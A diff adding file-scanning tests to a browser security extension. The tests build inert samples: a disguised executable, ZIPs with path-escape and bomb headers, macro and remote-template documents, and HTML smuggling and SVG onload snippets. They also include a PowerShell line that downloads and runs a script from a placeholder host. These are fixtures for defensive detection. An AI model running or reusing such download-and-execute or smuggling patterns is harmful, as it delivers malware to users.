@@ -3,6 +3,7 @@ import test from 'node:test';
 import assert from 'node:assert/strict';
 import { readFileSync, readdirSync } from 'node:fs';
 import { createRequire } from 'node:module';
+import { crc32, deflateRawSync } from 'node:zlib';
 
 const require = createRequire(import.meta.url);
 const file = (path) => new URL(`../extension/${path}`, import.meta.url);
@@ -17,8 +18,8 @@ globalThis.chrome = {
     async remove(key) { delete store[key]; },
   } },
 };
-for (const name of ['heuristics', 'storage', 'search_lists', 'text_signals']) require(file(`shared/${name}.js`).pathname);
-const { heuristics: H, storage: S, textSignals: T, searchLists } = globalThis.Nobite;
+for (const name of ['heuristics', 'files', 'storage', 'search_lists', 'text_signals']) require(file(`shared/${name}.js`).pathname);
+const { heuristics: H, files: F, storage: S, textSignals: T, searchLists } = globalThis.Nobite;
 
 const score = (href, extra = {}) => H.analyzeLink({ href, rawHref: href, ...extra });
 const ids = (result) => result.reasons.map((r) => r.id);
@@ -38,6 +39,13 @@ test('docs: the test table and store summary match the code', () => {
   for (const { check, href, text, level } of links) {
     const row = `| ${check} | \`${text ? `[${text}](${href})` : href}\` | ${level[0].toUpperCase()}${level.slice(1)} |`;
     assert.ok(doc('TESTING.md').includes(row), `docs/TESTING.md should contain: ${row}`);
+  }
+  // The ready-made download has to be rebuilt with tools/package.mjs after a change.
+  const zipped = readFileSync(new URL('../download/nobite.zip', import.meta.url));
+  for (const name of ['background/service_worker.js', 'shared/files.js', 'shared/heuristics.js', 'popup/popup.js']) {
+    const checksum = Buffer.alloc(4);
+    checksum.writeUInt32LE(crc32(read(name)));
+    assert.ok(zipped.includes(checksum), `download/nobite.zip has an old ${name}`);
   }
   assert.ok(doc('STORE.md').includes(JSON.parse(read('manifest.json').replace(/^\s*\/\/.*$/gm, '')).description));
 });
@@ -137,16 +145,16 @@ test('privacy rules: valid, unique, and in step with the code', () => {
 
 test('manifest: every file exists, permissions are the documented minimum', () => {
   const manifest = JSON.parse(read('manifest.json').replace(/^\s*\/\/.*$/gm, ''));
-  assert.deepEqual(manifest.permissions.toSorted(), ['alarms', 'declarativeNetRequestFeedback', 'declarativeNetRequestWithHostAccess', 'storage']);
+  assert.deepEqual(manifest.permissions.toSorted(), ['alarms', 'declarativeNetRequestFeedback', 'declarativeNetRequestWithHostAccess', 'downloads', 'storage']);
   assert.equal(manifest.web_accessible_resources, undefined);
   assert.ok(manifest.description.length <= 132, 'the Web Store limit is 132 characters');
   const files = [manifest.background.service_worker, manifest.action.default_popup, ...Object.values(manifest.icons),
-    ...manifest.content_scripts.flatMap((c) => [...c.js, ...(c.css ?? [])]), 'warning/warning.html'];
+    ...manifest.content_scripts.flatMap((c) => [...c.js, ...(c.css ?? [])]), 'warning/warning.html', 'welcome/welcome.html', 'files/files.html'];
   for (const path of files) assert.ok(read(path).length, path);
 });
 
 test('no remote code, and only deep_scan.js talks to the network', () => {
-  for (const dir of ['background', 'content', 'popup', 'shared', 'warning']) {
+  for (const dir of ['background', 'content', 'files', 'popup', 'shared', 'warning', 'welcome']) {
     for (const name of readdirSync(file(dir))) {
       const code = read(`${dir}/${name}`);
       assert.doesNotMatch(code, /\beval\(|new Function|innerHTML|insertAdjacentHTML|document\.write/, `${dir}/${name}`);
@@ -169,7 +177,7 @@ test('storage: hostile or damaged input falls back to safe values', () => {
   const settings = S.cleanSettings({ paused: 'yes', ads: 'explode', shields: { links: false, extra: true }, __proto__: { polluted: 1 }, junk: 1 });
   assert.equal(settings.paused, false);
   assert.equal(settings.ads, 'dim');
-  assert.deepEqual(settings.shields, { links: false, privacy: true, search: true, trust: true });
+  assert.deepEqual(settings.shields, { links: false, files: true, privacy: true, search: true, trust: true });
   assert.ok(!('junk' in settings));
   assert.deepEqual(S.cleanLists({ allow: ['a.example', 'b.example', 5, 'bad domain'], block: ['B.example'] }), { allow: ['a.example'], block: ['b.example'], pausedSites: [] });
   const notes = S.cleanNotes(JSON.parse('{"__proto__":{"rating":5},"a.example":{"rating":9,"note":" hi "},"b.example":{}}'));
@@ -263,4 +271,140 @@ test('pop-ups: marketing may be hidden; paywalls, logins, consent and checkout n
   assert.ok(!hide('Join our newsletter', { hasPasswordField: true }));
   assert.ok(!hide('Join our newsletter', { hasSensitiveField: true }));
   assert.ok(!hide('Join our newsletter', { hasEmailField: false }), 'one weak match without an email field is not enough');
+});
+
+// ───────────────────────── Files ─────────────────────────
+// Every sample is built here from harmless bytes. None of them can run.
+
+/** A ZIP from { name: text } or { name: { text, locked, full } }. */
+function zip(files) {
+  const parts = [], directory = [];
+  let offset = 0;
+  for (const [name, value] of Object.entries(files)) {
+    const { text = '', locked = false, full } = typeof value === 'string' ? { text: value } : value;
+    const data = Buffer.from(text), packed = deflateRawSync(data), title = Buffer.from(name);
+    const common = Buffer.alloc(26);
+    common.writeUInt16LE(20, 0); common.writeUInt16LE(locked ? 1 : 0, 2); common.writeUInt16LE(8, 4);
+    common.writeUInt32LE(crc32(data), 10); common.writeUInt32LE(packed.length, 14); common.writeUInt32LE(full ?? data.length, 18); common.writeUInt16LE(title.length, 22);
+    const tail = Buffer.alloc(14); tail.writeUInt32LE(offset, 10);
+    parts.push(Buffer.from('PK\x03\x04'), common, title, packed);
+    directory.push(Buffer.from('PK\x01\x02'), Buffer.from([20, 0]), common, tail, title);
+    offset += 30 + title.length + packed.length;
+  }
+  const central = Buffer.concat(directory), end = Buffer.alloc(18);
+  end.writeUInt16LE(Object.keys(files).length, 4); end.writeUInt16LE(Object.keys(files).length, 6);
+  end.writeUInt32LE(central.length, 8); end.writeUInt32LE(offset, 12);
+  return Buffer.concat([...parts, central, Buffer.from('PK\x05\x06'), end]);
+}
+/** The headers of a Windows program with nothing behind them. */
+function programStub(signed) {
+  const bytes = Buffer.alloc(1024);
+  bytes.write('MZ'); bytes.writeUInt32LE(128, 60); bytes.write('PE\0\0', 128, 'latin1');
+  bytes.writeUInt16LE(0x20b, 152);
+  if (signed) { bytes.writeUInt32LE(900, 152 + 112 + 32); bytes.writeUInt32LE(100, 152 + 112 + 36); }
+  return bytes;
+}
+const utf16 = (text) => Buffer.from(text, 'utf16le');
+const OLE = Buffer.from('d0cf11e0a1b11ae1', 'hex');
+const check = (name, content, options) => F.checkFile(new Blob([content]), { name, ...options });
+const expect = async (name, content, level, ...wanted) => {
+  const result = await check(name, content);
+  assert.equal(result.level, level, `${name}: ${result.score} ${ids(result)}`);
+  for (const id of wanted) assert.ok(ids(result).includes(id), `${name}: missing ${id}, got ${ids(result)}`);
+  return result;
+};
+const OFFICE = { '[Content_Types].xml': '<Types/>', 'word/document.xml': '<w:document/>' };
+
+test('files: ordinary files show no warning signs', async () => {
+  await expect('letter.pdf', '%PDF-1.7\n1 0 obj << /Type /Catalog >>', 'safe');
+  await expect('photo.jpg', Buffer.from('ffd8ffe000104a464946', 'hex'), 'safe');
+  await expect('photo.jpg', Buffer.concat([Buffer.from('RIFF\0\0\0\0WEBPVP8 ', 'latin1')]), 'safe');
+  await expect('notes.txt', 'Buy milk', 'safe');
+  await expect('essay.docx', zip(OFFICE), 'safe');
+  await expect('old.doc', Buffer.concat([OLE, Buffer.alloc(600)]), 'safe');
+  await expect('photos.zip', zip({ 'a.jpg': 'x', 'b/c.png': 'y' }), 'safe');
+  await expect('song.mp3', Buffer.from('ID3\x04\0\0', 'latin1'), 'safe');
+  await expect('drawing.svg', '<?xml version="1.0"?><svg xmlns="http://www.w3.org/2000/svg"><path d="M0 0"/></svg>', 'safe');
+  await expect('empty.txt', '', 'safe');
+  await expect('README', 'Hello', 'safe');
+  assert.equal((await check('letter.pdf', '%PDF-1.7')).label, 'No warning signs', 'never called safe');
+});
+
+test('files: names that hide what a file is', async () => {
+  await expect('invoice.pdf.exe', programStub(true), 'danger', 'name-decoy');
+  await expect('photo\u202Egpj.exe', programStub(true), 'danger', 'name-flipped');
+  await expect(`statement${' '.repeat(40)}.scr`, programStub(true), 'danger', 'name-padded');
+  assert.equal(F.checkDownload({ name: 'C:\\Users\\x\\Downloads\\invoice.pdf.exe' }).level, 'danger');
+  assert.equal(F.checkDownload({ name: '/home/x/jquery.min.js' }).level, 'caution');
+  assert.equal(F.checkDownload({ name: 'holiday.photos.zip' }).level, 'caution');
+  assert.equal(F.checkDownload({ name: 'report.v2.pdf' }).level, 'safe');
+});
+
+test('files: the contents decide, whatever the name says', async () => {
+  await expect('invoice.pdf', programStub(true), 'danger', 'mismatch');
+  await expect('photos.zip', programStub(true), 'danger', 'mismatch');
+  await expect('data.bin', programStub(true), 'caution', 'type');
+  await expect('letter.pdf', '<!DOCTYPE html><title>404</title>', 'caution', 'mismatch');
+  await expect('game', Buffer.from('\x7fELF\x02\x01', 'latin1'), 'caution', 'type');
+});
+
+test('files: programs, signatures and scripts', async () => {
+  const signed = await expect('setup.exe', programStub(true), 'caution', 'type');
+  assert.ok(!ids(signed).includes('unsigned'));
+  assert.match(signed.notes.join(), /did not verify/);
+  await expect('setup.exe', programStub(false), 'caution', 'unsigned');
+  await expect('clean.bat', '@echo off\r\ndir', 'caution', 'type');
+  await expect('update.ps1', "iex (New-Object Net.WebClient).DownloadString('https://x.example')", 'danger', 'script-fetch');
+  await expect('Invoice.lnk', Buffer.concat([Buffer.from('4c0000000114020000000000', 'hex'), utf16('C:\\Windows\\System32\\cmd.exe')]), 'danger', 'shortcut-tool');
+});
+
+test('files: documents', async () => {
+  await expect('form.docm', zip({ ...OFFICE, 'word/vbaProject.bin': 'x' }), 'caution', 'macros');
+  await expect('sheet.xls', Buffer.concat([OLE, utf16('_VBA_PROJECT')]), 'caution', 'macros');
+  await expect('locked.docx', Buffer.concat([OLE, utf16('EncryptedPackage')]), 'safe', 'locked');
+  await expect('cv.docx', zip({ ...OFFICE, 'word/_rels/settings.xml.rels': '<Relationship Type="http://x/attachedTemplate" Target="https://x.example/t.dotm" TargetMode="External"/>' }), 'danger', 'remote-template');
+  await expect('order.pdf', '%PDF-1.4 << /S /Launch /F (cmd) >>', 'caution', 'pdf-launch');
+  await expect('order.pdf', '%PDF-1.4 << /S /JavaScript >>', 'safe', 'pdf-script');
+  await expect('bank.html', '<html><form action="https://x.example"><input type="password">', 'danger', 'html-login');
+  await expect('voicemail.html', '<html><script>const b = new Blob([atob("eA==")]); URL.createObjectURL(b)</script>', 'danger', 'html-smuggle');
+  await expect('logo.svg', '<svg xmlns="http://www.w3.org/2000/svg" onload="x()"></svg>', 'danger', 'svg-code');
+});
+
+test('files: archives are listed without unpacking', async () => {
+  await expect('tool.zip', zip({ 'tool/tool.exe': 'x', 'tool/readme.txt': 'y' }), 'caution', 'zip-program');
+  await expect('photos.zip', zip({ 'IMG_001.jpg.exe': 'x' }), 'danger', 'zip-disguise');
+  await expect('invoice.zip', zip({ 'invoice.js.vbs': { text: 'x', locked: true } }), 'danger', 'zip-program', 'zip-locked');
+  await expect('x.zip', zip({ '../../Startup/a.txt': 'x' }), 'danger', 'zip-escape');
+  await expect('x.zip', zip({ 'a.txt': { text: 'x', full: 4_000_000_000 } }), 'danger', 'zip-bomb');
+  await expect('x.zip', zip({ 'inner.zip': 'x' }), 'safe', 'zip-nested');
+  await expect('x.zip', Buffer.from('PK\x03\x04 and then nothing useful'), 'caution', 'unreadable');
+  await expect('x.zip', Buffer.concat([Buffer.from('PK\x03\x04'), Buffer.from('PK\x05\x06'), Buffer.alloc(18, 0xff)]), 'caution', 'unreadable');
+  await expect('x.rar', Buffer.from('Rar!\x1a\x07\x01\0', 'latin1'), 'caution', 'type');
+});
+
+test('files: where a download came from counts', () => {
+  const from = (url, lists) => F.checkDownload({ name: 'notes.txt', size: 1, url, ...lists });
+  assert.equal(from('https://files.example/notes.txt').level, 'safe');
+  assert.deepEqual(ids(from('https://paypa1.example/notes.txt')), ['source']);
+  assert.equal(from('https://paypa1.example/notes.txt').level, 'danger');
+  assert.equal(from('https://bad.example/notes.txt', { block: ['bad.example'] }).level, 'danger');
+  const trusted = { url: 'https://good.example/a', allow: ['good.example'] };
+  assert.equal(F.checkDownload({ name: 'setup.exe', ...trusted }).level, 'safe', 'allowed sites may send programs');
+  assert.equal(F.checkDownload({ name: 'cv.pdf.exe', ...trusted }).level, 'danger', 'but not disguised ones');
+  assert.equal(F.checkDownload({ name: 'a.txt', url: 'blob:https://x.example/1' }).source, '');
+});
+
+test('files: fingerprint, sizes and damaged input', async () => {
+  assert.equal(await F.fingerprint(new Blob(['abc'])), 'ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad');
+  assert.deepEqual([0, 1, 1023, 1024, 1536, 1048576, 5e9].map(F.sizeText), ['0 bytes', '1 byte', '1023 bytes', '1 KB', '1.5 KB', '1 MB', '4.7 GB']);
+  // Cut and scrambled files must give a verdict, never an exception.
+  const samples = [zip({ ...OFFICE, 'word/vbaProject.bin': 'x', 'word/_rels/document.xml.rels': 'x'.repeat(500) }), programStub(true), Buffer.concat([OLE, utf16('_VBA_PROJECT')])];
+  let seed = 7;
+  const random = (n) => (seed = (seed * 48271) % 2147483647) % n;
+  for (let i = 0; i < 400; i++) {
+    const bytes = Buffer.from(samples[i % samples.length]);
+    for (let j = 0; j < 6; j++) bytes[random(bytes.length)] = random(256);
+    const result = await check(['a.docx', 'a.zip', 'a.exe', 'a'][i % 4], bytes.subarray(0, random(bytes.length) + 1));
+    assert.ok(result.ok && result.score >= 0 && result.score <= 100);
+  }
 });
